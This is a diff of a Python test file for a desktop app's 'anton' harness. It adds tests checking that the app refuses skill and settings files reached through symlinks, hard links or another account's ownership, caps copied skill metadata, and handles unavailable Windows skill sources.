-            'account owns or can change what it leads to. Run sudo chown -R "$USER" ~/.anton/ to make it yours, '
-            "then delete it, and restart Cowork"
+            f"account owns or can change what it leads to. {private_project.ROOTS_ANTON_HOME_FIX} Restart Cowork"
         )
         assert refusal == (
             "~/.anton/datasources.md is a link root or an administrator made, and another account owns or can "
-            "change what it leads to, so Cowork won't add the acme-warehouse engine to it. Run "
-            'sudo chown -R "$USER" ~/.anton/ to make it yours, then delete it, and try again.'
+            "change what it leads to, so Cowork won't add the acme-warehouse engine to it. "
+            f"{private_project.ROOTS_ANTON_HOME_FIX} Try again."
         )
     else:
         assert [record.reason for record in left_out] == ["unchecked"]
@@ -12571,3 +12571,118 @@ async def test_the_artifact_routes_resolve_a_path_off_the_event_loop(monkeypatch
 
     assert refused.value.status_code == 400
     assert len(threads) == 1 and threads[0] != threading.get_ident()
+
+
+def test_desktop_enables_antons_own_checked_settings_source(monkeypatch):
+    from anton.config import settings
+    from cowork.harnesses.anton_harness.settings import keep_anton_settings_to_the_users_files
+
+    class LazyChain(tuple):
+        pass
+
+    enabled = []
+    monkeypatch.setitem(settings.AntonSettings.model_config, "env_file", LazyChain())
+    monkeypatch.setattr(settings, "leave_out_env_files_not_own", lambda: enabled.append(True), raising=False)
+    keep_anton_settings_to_the_users_files()
+    assert enabled == [True]
+
+
+@posix_only
+@pytest.mark.usefixtures("desktop")
+@pytest.mark.parametrize("cap", ["entries", "bytes"])
+def test_a_turn_bounds_the_metadata_of_many_small_skills(tmp_path, monkeypatch, cap):
+    for slug in ("a", "b", "c", "d"):
+        skill = _plant_skill(tmp_path, slug)
+        (skill / "SKILL.md").write_bytes(b"x" * 50)
+    if cap == "entries":
+        monkeypatch.setattr(private_project, "SKILL_COPY_METADATA_MAX_ENTRIES", 4)
+    else:
+        monkeypatch.setattr(private_project, "SKILL_COPY_METADATA_MAX_BYTES", 100)
+    outcomes = private_project.copy_project_skills(tmp_path / "skills", tmp_path / "snapshot")
+    assert [item.left_out is None for item in outcomes] == [True, True, False, False]
+    assert _copied(tmp_path / "snapshot") == ["a", "a/SKILL.md", "b", "b/SKILL.md"]
+
+
+@posix_only
+@pytest.mark.usefixtures("desktop")
+def test_a_destination_collision_leaves_the_previous_skill_alone(tmp_path, monkeypatch):
+    _plant_skill(tmp_path, "charts")
+    snapshot = tmp_path / "snapshot"
+    mkdir = Path.mkdir
+
+    def collision(folder, *args, **kwargs):
+        if folder == snapshot / "charts":
+            mkdir(folder)
+            (folder / "SKILL.md").write_bytes(b"previous")
+        return mkdir(folder, *args, **kwargs)
+
+    monkeypatch.setattr(Path, "mkdir", collision)
+    [outcome] = private_project.copy_project_skills(tmp_path / "skills", snapshot)
+    assert outcome.left_out is not None
+    assert (snapshot / "charts" / "SKILL.md").read_bytes() == b"previous"
+
+
+@posix_only
+@pytest.mark.usefixtures("desktop")
+@pytest.mark.parametrize("where", ["source", "entry"])
+def test_an_unavailable_windows_skill_source_is_optional(tmp_path, monkeypatch, where):
+    class Disconnected(Exception):
+        pass
+
+    def disconnect(*args, **kwargs):
+        raise Disconnected
+
+    _plant_skill(tmp_path, "charts")
+    monkeypatch.setattr(private_project, "_windows_api_errors", lambda: (Disconnected,))
+    monkeypatch.setattr(private_project, "_enter_skills_root" if where == "source" else "_skill_entry_owner", disconnect)
+    [outcome] = private_project.copy_project_skills(tmp_path / "skills", tmp_path / "snapshot")
+    assert outcome.left_out.reason is SkillCopySkip.UNREADABLE
+    assert _copied(tmp_path / "snapshot") == []
+
+
+@posix_only
+@pytest.mark.usefixtures("desktop")
+def test_nested_links_are_checked_before_store_metadata_is_parsed(monkeypatch, tmp_path):
+    from cowork.services import skills
+
+    stored = _the_users_store_skill("charts")
+    service = skills.SkillService(None)
+    assert service._is_the_users_skill(stored)
+    target = tmp_path / "foreign.md"
+    target.write_bytes((stored / "SKILL.md").read_bytes())
+    (stored / "SKILL.md").unlink()
+    (stored / "SKILL.md").symlink_to(target)
+    report_entries_as_another_accounts(monkeypatch, target.name)
+    original = skills._skill_from_dir
+
+    def checked(folder, **kwargs):
+        assert folder != stored
+        return original(folder, **kwargs)
+
+    monkeypatch.setattr(skills, "_skill_from_dir", checked)
+    assert stored not in {entry.path for entry in skills.linked_turn_skills(service=service, project_name=None)}
+    source = tmp_path / "project" / "skills"
+    source.mkdir(parents=True)
+    (source / "charts").symlink_to(stored, target_is_directory=True)
+    [result] = private_project.copy_project_skills(source, tmp_path / "snapshot")
+    assert result.left_out is not None
+    assert not (tmp_path / "snapshot" / "charts").exists()
+
+
+@posix_only
+@pytest.mark.parametrize("mode", [0o700, 0o755])
+def test_a_hard_link_at_the_marker_cannot_certify_a_failed_walk(project, monkeypatch, mode):
+    root = project / ".anton"
+    root.mkdir()
+    root.chmod(mode)
+    outside = project / "outside"
+    _write_marker(outside, mode=0o664)
+    os.link(outside, root / private_project.PRIVATE_TREE_MARKER)
+    _plant(root, "context/notes/planted.md")
+    report_entries_as_another_accounts(monkeypatch, "planted.md")
+
+    for _ in range(2):
+        with pytest.raises(PrivateFolderRefused, match="planted.md"):
+            _protect(project)
+        assert _mode(outside) == 0o664
+        assert json.loads(outside.read_text()) == {"tightenedAt": "2026-11-27T12:00:00.000Z"}
